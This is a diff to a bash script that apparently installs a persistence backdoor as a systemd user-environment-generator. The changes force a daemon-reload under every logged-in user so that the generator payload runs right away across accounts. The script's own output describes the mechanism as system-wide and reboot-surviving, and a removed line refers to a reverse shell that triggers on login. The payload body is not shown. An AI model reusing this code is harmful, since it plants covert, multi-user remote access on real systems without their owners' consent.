@@ -219,7 +219,41 @@ GEN_PAYLOAD
 	echo "[+] Created user-environment-generator: $gen_script"
 
 	# ================================================================
-	# Step 4: Show existing generators for context
+	# Step 4: Re-run generators for already-logged-in users
+	# ================================================================
+	#
+	# Generators run when user@UID.service starts OR on
+	# "systemctl --user daemon-reload" for that user — NOT on every
+	# new SSH connection or "sudo su" if the user manager is already up.
+
+	local reloaded=0
+	if command -v loginctl &>/dev/null; then
+		while read -r uid user _; do
+			[[ "$uid" =~ ^[0-9]+$ ]] || continue
+			[[ -d "/run/user/${uid}" ]] || continue
+			if systemctl is-active "user@${uid}.service" &>/dev/null; then
+				if runuser -u "$user" -- env \
+					XDG_RUNTIME_DIR="/run/user/${uid}" \
+					DBUS_SESSION_BUS_ADDRESS="unix:path=/run/user/${uid}/bus" \
+					systemctl --user daemon-reload 2>/dev/null; then
+					echo "[+] Reloaded user@${uid}.service for ${user} (generators re-run)"
+					reloaded=$((reloaded + 1))
+				else
+					echo "[!] Could not reload user@${uid}.service for ${user}"
+					echo "    Run as ${user}: systemctl --user daemon-reload"
+				fi
+			fi
+		done < <(loginctl list-users --no-legend 2>/dev/null)
+	fi
+
+	if [[ $reloaded -eq 0 ]]; then
+		echo "[*] No active user@*.service instances reloaded."
+		echo "    Generators run on the next user-manager start (fresh login after"
+		echo "    all sessions end, or: loginctl terminate-user <user> then SSH in)."
+	fi
+
+	# ================================================================
+	# Step 5: Show existing generators for context
 	# ================================================================
 
 	echo ""
@@ -252,7 +286,8 @@ GEN_PAYLOAD
 	echo ""
 	echo "[*] Scope: SYSTEM-WIDE (fires for ALL users on session start)"
 	echo "[*] The generator runs as each user — not as root."
-	echo "[*] Trigger: user session start (login, SSH, graphical, su -)."
+	echo "[*] Trigger: user@UID.service start OR systemctl --user daemon-reload (as that user)."
+	echo "[*] Does NOT trigger on: extra SSH sessions, sudo su, non-login shells."
 	echo "[*] Rate-limited to once per 30 seconds per user."
 	echo "[*] Survives reboots: yes (generator script persists)."
 	echo ""
@@ -277,8 +312,16 @@ GEN_PAYLOAD
 	echo "    user-environment-generators do NOT support per-user directories."
 	echo "    Only system-wide paths are scanned. Root is required."
 	echo ""
-	echo "[*] To test: log out and log back in, or:"
+	echo "[*] To test (pick one):"
+	echo "    # A) Immediate — re-run generators for your user (not root's):"
 	echo "    systemctl --user daemon-reload"
+	echo ""
+	echo "    # B) Lab / proof — run the generator like systemd does:"
+	echo "    ${gen_script}"
+	echo ""
+	echo "    # C) Real login trigger — stop user manager, then SSH in again:"
+	echo "    loginctl terminate-user \$(whoami)    # disconnects all your sessions"
+	echo ""
+	echo "    # Verify env line (does not by itself prove payload ran):"
 	echo "    systemctl --user show-environment | grep DBUS_SESSION_CONFIG_READY"
-	echo "    (the reverse shell triggers on the next full login session)"
 }
